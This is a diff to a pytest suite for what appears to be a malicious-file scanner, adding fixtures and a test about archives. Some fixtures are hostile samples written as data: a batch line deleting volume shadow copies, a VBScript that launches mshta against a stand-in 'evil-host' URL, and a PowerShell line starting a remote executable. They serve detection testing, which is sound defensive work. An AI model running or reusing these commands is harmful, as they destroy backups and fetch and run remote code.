@@ -43,6 +43,7 @@ def test_address_of_a_file_not_rated_high_is_held_back(tmp_path):
 
 @pytest.mark.parametrize('name, raw, want', [
     ('invoice.pdf.lnk', b.lnk('C:\\Program Files\\App\\app.exe'), 'high'), ('a.rar', b'Rar!\x1a\x07\x01\0' + bytes(50), 'not judged'), ('a.exe', b'MZ' + bytes(300), 'not judged'), ('n.txt', b'just a note', 'nothing found'),
+    ('v.vbs', b'u = "http://files.evil" & "-host.buzz/a"\nCreateObject("WScript.Shell").Run "mshta " & u, 0', 'high'), ('v.ps1', b"$u='https://vendor-site.buzz'+'/setup.exe'\nStart-Process $u", 'nothing found'),
     ('a.bat', b'@echo off\r\nvssadmin delete shadows /all /quiet', 'high'), ('locked.pdf', b.pdf({1: '<<>>'}).replace(b'/Root 1 0 R', b'/Root 1 0 R /Encrypt 9 0 R'), 'not judged')])
 def test_levels(tmp_path, name, raw, want): assert run(tmp_path, {name: raw})[3][name]['level'] == want
 
@@ -73,3 +74,8 @@ def test_many_reasons_are_cut_in_the_table():
 def test_explain_still_reads_the_file_table(tmp_path):
     _, out, _, _ = run(tmp_path, {'a.js': b'var a = 1;', 'b.txt': b'note'}); md = open(os.path.join(out, 'report.md'), encoding='utf-8').read()
     got = explain.files(md); assert {f['name'] for f in got} == {'a.js', 'b.txt'}
+
+
+def test_archives_are_not_called_disk_images(tmp_path):
+    _, out, _, _ = run(tmp_path, {'a.zip': b.zipped({'x.js': 'var a = 1;'}), 'b.zip': b.zipped({'y.js': 'var b = 1;'})})
+    assert explain.images(open(os.path.join(out, 'report.md'), encoding='utf-8').read()) == []
